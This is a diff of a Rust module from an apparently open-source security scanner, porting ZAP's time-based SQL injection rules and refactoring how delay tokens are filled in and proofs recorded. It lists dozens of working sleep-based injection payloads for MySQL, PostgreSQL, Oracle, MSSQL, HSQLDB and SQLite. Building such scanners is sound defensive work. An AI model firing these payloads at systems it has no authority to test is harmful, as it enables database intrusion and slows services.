@@ -10,18 +10,16 @@
 //! `scan/active/rules/injection/sql_injection_*_timing.rs` (Apache-2.0).
 //!
 //! Each rule injects a payload that asks the database to pause and confirms,
-//! over the engine's [`timing`](crate::timing) helper, that the slow request is
+//! with [`confirm_delay`], that the slow request is
 //! reliably slower than a control by about the requested delay. Because they
 //! make the server wait, these rules are `intrusive` and off by default.
 
-use std::time::Duration;
-
 use oxytalon_model::{Confidence, Severity};
 
-use super::super::common::{by_strength, point};
-use crate::probe::{BoxFuture, Response};
+use super::super::common::{by_strength, confirm_delay, point};
+use crate::probe::BoxFuture;
 use crate::rule::{ActiveRule, AlertDef, Category, Cx, RuleScope};
-use crate::timing::{self, Timing};
+use crate::verify::{Proof, ProofKind};
 
 const DESC: &str = "SQL injection may be possible.";
 const SOLN: &str = "Do not trust client side input, even if there is client side validation in place.\n\
@@ -39,11 +37,13 @@ const REFS: &[&str] =
     &["https://cheatsheetseries.owasp.org/cheatsheets/SQL_Injection_Prevention_Cheat_Sheet.html"];
 
 const VALUE: &str = "<<<<ORIGINALVALUE>>>>";
-const SLEEP: &str = "<<<<SLEEP>>>>";
+const SLEEP: &str = "{delay}";
 
-/// Assemble a template into a payload with the original value and sleep token.
-fn assemble(template: &str, value: &str, sleep: &str) -> String {
-    template.replace(VALUE, value).replace(SLEEP, sleep)
+/// A template as the proof holds it: the original value filled in, and the
+/// delay as the database reads it ([`delayed`](crate::verify::proof::delayed)
+/// fills that).
+fn assemble(template: &str, value: &str, delay: &str) -> String {
+    template.replace(SLEEP, delay).replace(VALUE, value)
 }
 
 fn other_info(attack: &str, slow_ms: u128, value: &str, base_ms: u128) -> String {
@@ -56,9 +56,6 @@ fn other_info(attack: &str, slow_ms: u128, value: &str, base_ms: u128) -> String
     )
 }
 
-/// How a RDBMS writes a requested delay of `secs` whole seconds.
-type Token = fn(u64) -> String;
-
 /// One time-based SQL injection rule.
 struct Spec {
     id: &'static str,
@@ -67,36 +64,9 @@ struct Spec {
     templates: &'static [&'static str],
     /// Templates tried at LOW, MEDIUM, HIGH, INSANE.
     limits: [usize; 4],
-    token: Token,
-}
-
-/// Confirm that one template's payload controls the response time: send a slow
-/// payload and an instant control in alternating rounds and require the engine's
-/// timing helper to attribute the delay to the payload.
-async fn confirm(cx: &Cx<'_>, make: impl Fn(u64) -> String) -> Option<(String, Response, u128)> {
-    const ROUNDS: usize = 2;
-    for &secs in timing::delays(cx.strength()) {
-        let delay = Duration::from_secs(secs);
-        let mut rounds = Vec::new();
-        let mut last_slow = None;
-        let mut payload = String::new();
-        for _ in 0..ROUNDS {
-            if cx.stopped() {
-                return None;
-            }
-            payload = make(secs);
-            let slow = cx.send_payload_delayed(&payload, delay).await.ok()?;
-            let control = cx.send_payload(&make(0)).await.ok()?;
-            rounds.push((slow.duration, control.duration));
-            last_slow = Some(slow);
-        }
-        if timing::attributable(delay, &rounds) == Timing::Confirmed {
-            let slow = last_slow?;
-            let ms = slow.duration.as_millis();
-            return Some((payload, slow, ms));
-        }
-    }
-    None
+    /// How the database writes a delay (see
+    /// [`delayed`](crate::verify::proof::delayed)).
+    delay: &'static str,
 }
 
 async fn scan(cx: &Cx<'_>, spec: &Spec) {
@@ -106,12 +76,11 @@ async fn scan(cx: &Cx<'_>, spec: &Spec) {
         if cx.stopped() {
             return;
         }
-        if let Some((payload, resp, slow_ms)) =
-            confirm(cx, |secs| assemble(template, &value, &(spec.token)(secs))).await
-        {
+        let template = assemble(template, &value, spec.delay);
+        if let Some((payload, resp)) = confirm_delay(cx, &template).await {
             let info = other_info(
                 &payload,
-                slow_ms,
+                resp.duration.as_millis(),
                 &value,
                 cx.base_response().duration.as_millis(),
             );
@@ -119,7 +88,8 @@ async fn scan(cx: &Cx<'_>, spec: &Spec) {
                 .alert
                 .raise(Some(param.clone()), "")
                 .payload(payload)
-                .other_info(info);
+                .other_info(info)
+                .proof(Proof::new(ProofKind::Timing { template }));
             cx.report(finding, &resp);
             return;
         }
@@ -128,7 +98,7 @@ async fn scan(cx: &Cx<'_>, spec: &Spec) {
 
 macro_rules! sql_timing_rule {
     ($rule:ident, $spec:ident, $alert:ident, $id:literal, $plugin:literal, $name:literal,
-     $templates:ident, $limits:expr, $token:expr) => {
+     $templates:ident, $limits:expr, $delay:expr) => {
         static $alert: AlertDef = AlertDef {
             alert_ref: stringify!($plugin),
             name: $name,
@@ -146,7 +116,7 @@ macro_rules! sql_timing_rule {
             alert: &$alert,
             templates: &$templates,
             limits: $limits,
-            token: $token,
+            delay: $delay,
         };
         pub struct $rule;
         impl ActiveRule for $rule {
@@ -187,31 +157,30 @@ macro_rules! sql_timing_rule {
 
 // MySQL >= 5.0.12 sleep(); ZAP SqlInjectionMySqlTimingScanRule.
 const MYSQL: [&str; 21] = [
-    "<<<<ORIGINALVALUE>>>> / sleep(<<<<SLEEP>>>>) ",
-    "<<<<ORIGINALVALUE>>>>' / sleep(<<<<SLEEP>>>>) / '",
-    "<<<<ORIGINALVALUE>>>>\" / sleep(<<<<SLEEP>>>>) / \"",
-    "<<<<ORIGINALVALUE>>>> and 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>' and 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" and 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>> where 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>' where 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" where 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>> or 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>' or 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" or 0 in (select sleep(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>> where 0 in (select sleep(<<<<SLEEP>>>>) ) ",
-    "<<<<ORIGINALVALUE>>>>' where 0 in (select sleep(<<<<SLEEP>>>>) ) and ''='",
-    "<<<<ORIGINALVALUE>>>>\" where 0 in (select sleep(<<<<SLEEP>>>>) ) and \"\"=\"",
-    "<<<<ORIGINALVALUE>>>> and 0 in (select sleep(<<<<SLEEP>>>>) ) ",
-    "<<<<ORIGINALVALUE>>>>' and 0 in (select sleep(<<<<SLEEP>>>>) ) and ''='",
-    "<<<<ORIGINALVALUE>>>>\" and 0 in (select sleep(<<<<SLEEP>>>>) ) and \"\"=\"",
-    "<<<<ORIGINALVALUE>>>> or 0 in (select sleep(<<<<SLEEP>>>>) ) ",
-    "<<<<ORIGINALVALUE>>>>' or 0 in (select sleep(<<<<SLEEP>>>>) ) and ''='",
-    "<<<<ORIGINALVALUE>>>>\" or 0 in (select sleep(<<<<SLEEP>>>>) ) and \"\"=\"",
+    "<<<<ORIGINALVALUE>>>> / sleep({delay}) ",
+    "<<<<ORIGINALVALUE>>>>' / sleep({delay}) / '",
+    "<<<<ORIGINALVALUE>>>>\" / sleep({delay}) / \"",
+    "<<<<ORIGINALVALUE>>>> and 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>' and 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" and 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>> where 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>' where 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" where 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>> or 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>' or 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" or 0 in (select sleep({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>> where 0 in (select sleep({delay}) ) ",
+    "<<<<ORIGINALVALUE>>>>' where 0 in (select sleep({delay}) ) and ''='",
+    "<<<<ORIGINALVALUE>>>>\" where 0 in (select sleep({delay}) ) and \"\"=\"",
+    "<<<<ORIGINALVALUE>>>> and 0 in (select sleep({delay}) ) ",
+    "<<<<ORIGINALVALUE>>>>' and 0 in (select sleep({delay}) ) and ''='",
+    "<<<<ORIGINALVALUE>>>>\" and 0 in (select sleep({delay}) ) and \"\"=\"",
+    "<<<<ORIGINALVALUE>>>> or 0 in (select sleep({delay}) ) ",
+    "<<<<ORIGINALVALUE>>>>' or 0 in (select sleep({delay}) ) and ''='",
+    "<<<<ORIGINALVALUE>>>>\" or 0 in (select sleep({delay}) ) and \"\"=\"",
 ];
-fn secs(x: u64) -> String {
-    x.to_string()
-}
+/// Whole seconds.
+const SECS: &str = "{delay}";
 sql_timing_rule!(
     SqlInjectionMySqlTiming,
     MYSQL_SPEC,
@@ -221,26 +190,26 @@ sql_timing_rule!(
     "SQL Injection - MySQL (Time Based)",
     MYSQL,
     [6, 10, 12, 21],
-    secs
+    SECS
 );
 
 // PostgreSQL pg_sleep(); ZAP SqlInjectionPostgreSqlTimingScanRule.
 const POSTGRES: [&str; 15] = [
-    "case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end -- ",
-    "'case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end -- ",
-    "\"case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end -- ",
-    "<<<<ORIGINALVALUE>>>> / case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ",
-    "<<<<ORIGINALVALUE>>>>' / case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end / '",
-    "<<<<ORIGINALVALUE>>>>\" / case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end / \"",
-    "<<<<ORIGINALVALUE>>>> where 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>>' where 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" where 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>> and 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>>' and 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" and 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>> or 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>>' or 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" or 0 in (select case when cast(pg_sleep(<<<<SLEEP>>>>) as varchar) > '' then 0 else 1 end ) -- ",
+    "case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end -- ",
+    "'case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end -- ",
+    "\"case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end -- ",
+    "<<<<ORIGINALVALUE>>>> / case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ",
+    "<<<<ORIGINALVALUE>>>>' / case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end / '",
+    "<<<<ORIGINALVALUE>>>>\" / case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end / \"",
+    "<<<<ORIGINALVALUE>>>> where 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>>' where 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" where 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>> and 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>>' and 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" and 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>> or 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>>' or 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" or 0 in (select case when cast(pg_sleep({delay}) as varchar) > '' then 0 else 1 end ) -- ",
 ];
 sql_timing_rule!(
     SqlInjectionPostgreSqlTiming,
@@ -251,23 +220,23 @@ sql_timing_rule!(
     "SQL Injection - PostgreSQL (Time Based)",
     POSTGRES,
     [3, 5, 10, 15],
-    secs
+    SECS
 );
 
 // Oracle DBMS_SESSION.SLEEP(); ZAP SqlInjectionOracleTimingScanRule.
 const ORACLE: [&str; 12] = [
-    "(DBMS_SESSION.SLEEP(<<<<SLEEP>>>>))",
-    "<<<<ORIGINALVALUE>>>> / (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) ",
-    "<<<<ORIGINALVALUE>>>>' / (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) / '",
-    "<<<<ORIGINALVALUE>>>>\" / (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) / \"",
-    "<<<<ORIGINALVALUE>>>> and exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
-    "<<<<ORIGINALVALUE>>>>' and exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
-    "<<<<ORIGINALVALUE>>>>\" and exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
-    "<<<<ORIGINALVALUE>>>>) and exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
-    "<<<<ORIGINALVALUE>>>> or exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
-    "<<<<ORIGINALVALUE>>>>' or exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
-    "<<<<ORIGINALVALUE>>>>\" or exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
-    "<<<<ORIGINALVALUE>>>>) or exists (DBMS_SESSION.SLEEP(<<<<SLEEP>>>>)) -- ",
+    "(DBMS_SESSION.SLEEP({delay}))",
+    "<<<<ORIGINALVALUE>>>> / (DBMS_SESSION.SLEEP({delay})) ",
+    "<<<<ORIGINALVALUE>>>>' / (DBMS_SESSION.SLEEP({delay})) / '",
+    "<<<<ORIGINALVALUE>>>>\" / (DBMS_SESSION.SLEEP({delay})) / \"",
+    "<<<<ORIGINALVALUE>>>> and exists (DBMS_SESSION.SLEEP({delay})) -- ",
+    "<<<<ORIGINALVALUE>>>>' and exists (DBMS_SESSION.SLEEP({delay})) -- ",
+    "<<<<ORIGINALVALUE>>>>\" and exists (DBMS_SESSION.SLEEP({delay})) -- ",
+    "<<<<ORIGINALVALUE>>>>) and exists (DBMS_SESSION.SLEEP({delay})) -- ",
+    "<<<<ORIGINALVALUE>>>> or exists (DBMS_SESSION.SLEEP({delay})) -- ",
+    "<<<<ORIGINALVALUE>>>>' or exists (DBMS_SESSION.SLEEP({delay})) -- ",
+    "<<<<ORIGINALVALUE>>>>\" or exists (DBMS_SESSION.SLEEP({delay})) -- ",
+    "<<<<ORIGINALVALUE>>>>) or exists (DBMS_SESSION.SLEEP({delay})) -- ",
 ];
 sql_timing_rule!(
     SqlInjectionOracleTiming,
@@ -278,30 +247,27 @@ sql_timing_rule!(
     "SQL Injection - Oracle (Time Based)",
     ORACLE,
     [3, 5, 10, 12],
-    secs
+    SECS
 );
 
 // MSSQL WAITFOR DELAY 'hh:mm:ss'; ZAP SqlInjectionMsSqlTimingScanRule.
 const MSSQL: [&str; 15] = [
-    "<<<<ORIGINALVALUE>>>> WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>' WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>\" WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>) WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>) ' WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>) \" WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>)) WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>)) ' WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>)) \" WAITFOR DELAY '<<<<SLEEP>>>>' -- ",
-    "<<<<ORIGINALVALUE>>>>) WAITFOR DELAY '<<<<SLEEP>>>>' (",
-    "<<<<ORIGINALVALUE>>>>) ' WAITFOR DELAY '<<<<SLEEP>>>>' (",
-    "<<<<ORIGINALVALUE>>>>) \" WAITFOR DELAY '<<<<SLEEP>>>>' (",
-    "<<<<ORIGINALVALUE>>>>)) WAITFOR DELAY '<<<<SLEEP>>>>' ((",
-    "<<<<ORIGINALVALUE>>>>)) ' WAITFOR DELAY '<<<<SLEEP>>>>' ((",
-    "<<<<ORIGINALVALUE>>>>)) \" WAITFOR DELAY '<<<<SLEEP>>>>' ((",
+    "<<<<ORIGINALVALUE>>>> WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>' WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>\" WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>) WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>) ' WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>) \" WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>)) WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>)) ' WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>)) \" WAITFOR DELAY '{delay}' -- ",
+    "<<<<ORIGINALVALUE>>>>) WAITFOR DELAY '{delay}' (",
+    "<<<<ORIGINALVALUE>>>>) ' WAITFOR DELAY '{delay}' (",
+    "<<<<ORIGINALVALUE>>>>) \" WAITFOR DELAY '{delay}' (",
+    "<<<<ORIGINALVALUE>>>>)) WAITFOR DELAY '{delay}' ((",
+    "<<<<ORIGINALVALUE>>>>)) ' WAITFOR DELAY '{delay}' ((",
+    "<<<<ORIGINALVALUE>>>>)) \" WAITFOR DELAY '{delay}' ((",
 ];
-fn hms(x: u64) -> String {
-    format!("{}:{}:{}", x / 3600, (x % 3600) / 60, x % 60)
-}
 sql_timing_rule!(
     SqlInjectionMsSqlTiming,
     MSSQL_SPEC,
@@ -311,30 +277,27 @@ sql_timing_rule!(
     "SQL Injection - MsSQL (Time Based)",
     MSSQL,
     [6, 10, 12, 15],
-    hms
+    "{delay:hms}"
 );
 
 // Hypersonic (HSQLDB) java.lang.Thread.sleep(ms); ZAP SqlInjectionHypersonicTimingScanRule.
 const HYPERSONIC: [&str; 15] = [
-    "; select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
-    "'; select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
-    "\"; select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
-    "); select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
-    "<<<<ORIGINALVALUE>>>> / \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ",
-    "<<<<ORIGINALVALUE>>>>' / \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) / '",
-    "<<<<ORIGINALVALUE>>>>\" / \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) / \"",
-    "<<<<ORIGINALVALUE>>>> and exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>' and exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" and exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>) and exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>> or exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>' or exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>\" or exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
-    "<<<<ORIGINALVALUE>>>>) or exists ( select \"java.lang.Thread.sleep\"(<<<<SLEEP>>>>) ) -- ",
+    "; select \"java.lang.Thread.sleep\"({delay}) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
+    "'; select \"java.lang.Thread.sleep\"({delay}) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
+    "\"; select \"java.lang.Thread.sleep\"({delay}) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
+    "); select \"java.lang.Thread.sleep\"({delay}) from INFORMATION_SCHEMA.SYSTEM_COLUMNS where TABLE_NAME = 'SYSTEM_COLUMNS' and COLUMN_NAME = 'TABLE_NAME' -- ",
+    "<<<<ORIGINALVALUE>>>> / \"java.lang.Thread.sleep\"({delay}) ",
+    "<<<<ORIGINALVALUE>>>>' / \"java.lang.Thread.sleep\"({delay}) / '",
+    "<<<<ORIGINALVALUE>>>>\" / \"java.lang.Thread.sleep\"({delay}) / \"",
+    "<<<<ORIGINALVALUE>>>> and exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>' and exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" and exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>) and exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>> or exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>' or exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>\" or exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
+    "<<<<ORIGINALVALUE>>>>) or exists ( select \"java.lang.Thread.sleep\"({delay}) ) -- ",
 ];
-fn millis(x: u64) -> String {
-    (x * 1000).to_string()
-}
 sql_timing_rule!(
     SqlInjectionHypersonicTiming,
     HYPERSONIC_SPEC,
@@ -344,24 +307,21 @@ sql_timing_rule!(
     "SQL Injection - Hypersonic SQL (Time Based)",
     HYPERSONIC,
     [6, 10, 12, 15],
-    millis
+    "{delay*1000}"
 );
 
 // SQLite has no sleep(): a recursive CTE of N rows is the work. ZAP
-// SqlInjectionSqLiteTimingScanRule. The <<<<SLEEP>>>> token is whole seconds,
-// scaled here to a row count chosen to take at least that long.
-const SQLITE_ROWS_PER_SEC: u64 = 2_000_000;
+// SqlInjectionSqLiteTimingScanRule. The {delay} token is scaled to
+// a row count chosen to take at least that many seconds.
+const SQLITE_ROWS: &str = "{delay*2000000}";
 const SQLITE: [&str; 6] = [
-    "case (with recursive bp(i) as (select 1 union all select i+1 from bp limit <<<<SLEEP>>>>) select count(*) from bp) when 0 then 1 else 1 end ",
-    "<<<<ORIGINALVALUE>>>> * case (with recursive bp(i) as (select 1 union all select i+1 from bp limit <<<<SLEEP>>>>) select count(*) from bp) when 0 then 1 else 1 end ",
-    "<<<<ORIGINALVALUE>>>>' | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit <<<<SLEEP>>>>) select count(*) from bp) when 0 then \"\" else \"\" end | '",
-    "<<<<ORIGINALVALUE>>>>\" | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit <<<<SLEEP>>>>) select count(*) from bp) when 0 then \"\" else \"\" end | \"",
-    "<<<<ORIGINALVALUE>>>>' | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit <<<<SLEEP>>>>) select count(*) from bp) when 0 then \"\" else \"\" end --",
-    "<<<<ORIGINALVALUE>>>>\" | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit <<<<SLEEP>>>>) select count(*) from bp) when 0 then \"\" else \"\" end --",
+    "case (with recursive bp(i) as (select 1 union all select i+1 from bp limit {delay}) select count(*) from bp) when 0 then 1 else 1 end ",
+    "<<<<ORIGINALVALUE>>>> * case (with recursive bp(i) as (select 1 union all select i+1 from bp limit {delay}) select count(*) from bp) when 0 then 1 else 1 end ",
+    "<<<<ORIGINALVALUE>>>>' | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit {delay}) select count(*) from bp) when 0 then \"\" else \"\" end | '",
+    "<<<<ORIGINALVALUE>>>>\" | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit {delay}) select count(*) from bp) when 0 then \"\" else \"\" end | \"",
+    "<<<<ORIGINALVALUE>>>>' | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit {delay}) select count(*) from bp) when 0 then \"\" else \"\" end --",
+    "<<<<ORIGINALVALUE>>>>\" | case (with recursive bp(i) as (select 1 union all select i+1 from bp limit {delay}) select count(*) from bp) when 0 then \"\" else \"\" end --",
 ];
-fn rows(x: u64) -> String {
-    (x * SQLITE_ROWS_PER_SEC).to_string()
-}
 sql_timing_rule!(
     SqlInjectionSqLiteTiming,
     SQLITE_SPEC,
@@ -371,16 +331,21 @@ sql_timing_rule!(
     "SQL Injection - SQLite (Time Based)",
     SQLITE,
     [1, 3, 6, 6],
-    rows
+    SQLITE_ROWS
 );
 
 #[cfg(test)]
 mod tests {
+    use crate::probe::Response;
+    use std::time::Duration;
+
+    use super::super::super::common::delay_proof_fits;
     use super::*;
     use crate::points::{PointKind, PointOptions, points};
     use crate::policy::{Strength, Threshold};
     use crate::probe::FakeProbe;
     use crate::raw::target;
+    use crate::verify::proof::delayed;
 
     fn resp(secs: u64) -> Response {
         let mut r = Response::new(
@@ -428,7 +393,9 @@ mod tests {
             Threshold::Low,
         );
         rule.scan(&cx).await;
-        (cx.take_findings().len(), probe.count())
+        let found = cx.take_findings();
+        assert!(found.iter().all(delay_proof_fits));
+        (found.len(), probe.count())
     }
 
     #[tokio::test]
@@ -474,7 +441,7 @@ mod tests {
                 .nth(1)
                 .and_then(|s| s.split(')').next())
                 .and_then(|s| s.trim().parse::<u64>().ok())
-                .map(|rows| rows / SQLITE_ROWS_PER_SEC)
+                .map(|rows| rows / 2_000_000)
                 .unwrap_or(0)
         })
         .await;
@@ -498,8 +465,11 @@ mod tests {
 
     #[test]
     fn assembles_payloads() {
-        assert_eq!(assemble(MYSQL[1], "test", "5"), "test' / sleep(5) / '");
-        assert_eq!(hms(5), "0:0:5");
-        assert_eq!(hms(3661), "1:1:1");
+        let mysql = assemble(MYSQL[1], "test", SECS);
+        assert_eq!(delayed(&mysql, 5), "test' / sleep(5) / '");
+        let mssql = assemble(MSSQL[0], "test", MSSQL_SPEC.delay);
+        assert!(delayed(&mssql, 5).contains("'0:0:5'"));
+        let hsql = assemble(HYPERSONIC[4], "1", HYPERSONIC_SPEC.delay);
+        assert!(delayed(&hsql, 5).contains("(5000)"));
     }
 }
